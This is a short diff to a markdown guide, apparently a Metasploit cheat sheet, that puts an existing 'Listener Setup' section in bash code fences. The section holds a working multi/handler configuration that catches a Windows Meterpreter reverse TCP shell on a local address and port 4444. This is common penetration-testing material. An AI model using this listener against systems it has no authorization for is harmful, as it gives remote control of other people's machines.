@@ -156,13 +156,14 @@ Popular encoders:
 ---
 
 # 🧠 Listener Setup (Multi/Handler)
+```bash
 msfconsole
 use exploit/multi/handler
 set payload windows/meterpreter/reverse_tcp
 set LHOST 192.168.1.10
 set LPORT 4444
 run
-
+```
 ---
 
 # 🎯 Best Practices
